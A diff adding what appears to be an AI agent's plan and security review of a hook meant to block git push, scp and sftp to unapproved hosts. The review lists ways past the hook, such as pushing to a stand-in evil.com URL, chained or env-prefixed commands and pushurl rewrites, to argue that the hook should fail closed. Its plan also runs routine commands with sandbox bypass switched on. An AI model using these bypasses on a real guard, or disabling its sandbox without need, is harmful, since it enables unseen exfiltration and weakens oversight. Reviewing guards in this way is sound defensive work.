@@ -1,0 +1,49 @@
+### 1. What I would do
+
+1. **Orient and inspect the PR diff**
+   - Run `git status`, `git log -n 5`, and `git diff main...HEAD` (or `git show` on the PR branch/commits) via `run_command` (`BypassSandbox: true`, one bare command per call) to see every changed file, hook registration, and test file.
+   - Check `just --list` to find the repo's canonical test/lint recipes.
+
+2. **Analyze the hook and callers structurally**
+   - Call `resolve_repo` (and `index_folder` if unindexed) on `jcodemunch`, then use `get_file_outline` / `get_symbol_source` on the new hook and any shared hook helpers/config.
+   - Check how hooks are registered and invoked (expected stdin JSON schema, exit codes, fail-open vs. fail-closed behavior on parse errors).
+
+3. **Audit the security logic and test coverage**
+   - Inspect the exact `git push`, `scp`, and `sftp` matching logic for bypasses:
+     - `git push <other-remote>` or `git push <raw-url>` (where `origin` is ignored).
+     - `remote.origin.pushurl` (`git remote get-url --push origin` vs. `git remote get-url origin`).
+     - `git -C <other-dir> push` or `GIT_DIR=...` inspecting the wrong repo's `origin`.
+     - Substring/regex host-matching bugs (e.g., `our-server.evil.com`, `evil.com/our-server`, `insteadOf`/`pushInsteadOf` rewrites).
+     - Shell/path evasion: `/usr/bin/git`, `command git`, `env scp`, `VAR=1 scp`, chained commands (`&&`, `;`, `|`, newlines, subshells), or `rsync -e ssh`.
+     - Failure mode when `git remote get-url origin` exits non-zero (must fail closed, not open).
+   - Check how many of the 218 tests actually exercise the new hook vs. pre-existing suite tests.
+   - Write a small verification script in `/tmp/check_hook.py` with `write_file` to test these bypass payloads against the hook's parser/entrypoint without modifying the repo, and run it with `python3 /tmp/check_hook.py`.
+
+4. **Run the repo's test suite and pre-merge checks**
+   - Run `just test` (or `pytest` on the hook test files if `justfile` has no recipe) to verify the 218 tests locally.
+   - Run `get_changed_symbols`, `get_untested_symbols`, and `get_pr_risk_profile` via `jcodemunch` to check coverage and risk score.
+   - Save review notes to `/home/bill/.cache/agy-scratch/red-f48a8529`.
+
+---
+
+### 2. Final reply to William
+
+William — hold on merging until we verify the diff and close the bypass gaps in this hook design. "218 tests passing" doesn't tell us how many cover the new hook or whether it fails closed.
+
+**Blockers to check in the PR before merging today:**
+
+1. **`git remote get-url origin` is the wrong check for `git push`:**
+   - **Wrong remote / raw URL:** `git push upstream main` or `git push https://evil.com/repo.git` bypasses an `origin`-only check. The hook must inspect the push target in the command (or block explicit URLs and resolve the named remote, defaulting to `origin` only when no remote arg is given).
+   - **Push URL vs. fetch URL:** `git remote get-url origin` returns the fetch URL, not `remote.origin.pushurl`. Use `git remote get-url --push origin` (and check `insteadOf`/`pushInsteadOf` or resolve the effective push target).
+   - **`-C` / `GIT_DIR`:** `git -C /other/repo push evil` will pass if the hook runs `git remote get-url origin` in `cwd` instead of the target repo.
+   - **URL matching:** Host check must parse the URL/SCP-style target and match the exact host, not a substring (otherwise `our-server.evil.com` or `evil.com/our-server` passes).
+
+2. **Command-matching bypasses (`git`, `scp`, `sftp`):**
+   - Verify it catches full paths (`/usr/bin/scp`, `/usr/bin/git`), wrappers (`command`, `env`), env-prefixed calls (`GIT_SSH_COMMAND=... git push`), and compound commands (`&&`, `;`, `|`, newlines, `bash -c`).
+   - Confirm whether `rsync` over SSH or `ssh` heredocs/pipes are in scope or intentionally out of scope.
+
+3. **Fail-closed behavior & test scope:**
+   - If `git remote get-url` fails, JSON parsing fails, or the command can't be parsed cleanly, the hook must deny, not allow.
+   - Confirm how many of the 218 tests are new hook tests and that they cover the bypass cases above, not just happy-path `git push origin`.
+
+Send the repo path or PR branch/diff and I'll run the suite, test the bypass cases, and give a final merge/request-changes verdict.
